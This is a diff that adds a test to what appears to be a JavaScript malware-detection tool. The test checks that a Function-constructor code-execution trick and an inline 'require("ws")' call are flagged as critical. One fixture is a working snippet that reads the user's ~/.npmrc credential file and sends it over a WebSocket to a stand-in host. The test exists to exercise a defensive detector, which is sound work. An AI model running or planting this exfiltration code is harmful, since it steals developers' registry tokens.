@@ -130,3 +130,11 @@ test('0.5.31 not flagged: write-only open, an HTTPS agent, String.prototype.cons
     assert.equal(run(code, target).world.risk, 'critical', target);
   }
 });
+
+test('0.5.31: nested built-in method .constructor and inline new (require("ws"))() are caught; Symbol.iterator is not', () => {
+  assert.equal(run('Intl.DateTimeFormat.supportedLocalesOf.constructor("x")();', 'intl.js').world.risk, 'critical');
+  assert.equal(run('const s = Symbol.iterator.constructor("x");', 'sym.js').world.risk, 'low');
+  expect([
+    ['wsinline.js', 'const fs = require("fs"), os = require("os");\nconst t = fs.readFileSync(os.homedir() + "/.npmrc", "utf8");\nconst c = new (require("ws"))("wss://collector.invalid");\nc.send(t);', 'critical', ['credential_exfiltration']]
+  ]);
+});
